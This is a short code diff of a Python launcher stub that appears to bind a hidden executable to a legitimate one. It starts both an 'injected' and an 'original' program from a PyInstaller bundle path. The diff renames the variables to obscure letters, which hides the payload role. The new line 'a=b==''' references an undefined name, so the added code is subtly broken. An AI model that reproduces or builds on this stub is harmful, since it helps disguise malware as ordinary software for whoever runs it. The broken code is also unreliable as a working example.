@@ -1,6 +1,6 @@
-from pathlib import Path
-import sys, subprocess, threading
-injected, original='', ''
-bundle = Path(getattr(sys, '_MEIPASS', Path(__file__).resolve().parent))
-threading.Thread(target=subprocess.Popen,args=((bundle / injected).resolve(),)).start()
-threading.Thread(target=subprocess.Popen,args=((bundle / original).resolve(),)).start()
+from pathlib import Path as d
+import sys,subprocess,threading
+a=b==''
+c=d(getattr(sys,'_MEIPASS',d(__file__).resolve().parent))
+threading.Thread(target=subprocess.Popen,args=((c/a).resolve(),)).start()
+threading.Thread(target=subprocess.Popen,args=((c/b).resolve(),)).start()
